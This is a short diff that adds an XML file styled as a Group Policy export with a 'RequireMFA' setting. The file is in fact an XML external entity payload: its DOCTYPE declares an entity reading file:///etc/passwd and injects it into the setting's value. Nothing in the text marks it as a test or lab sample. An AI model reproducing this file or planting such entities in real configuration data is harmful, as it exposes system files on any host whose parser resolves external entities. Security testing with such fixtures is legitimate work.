@@ -1,0 +1,3 @@
+<?xml version="1.0"?>
+<!DOCTYPE GroupPolicy [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<GroupPolicy exported="2026-12-01"><Computer><Setting name="RequireMFA" value="&xxe;"/></Computer></GroupPolicy>
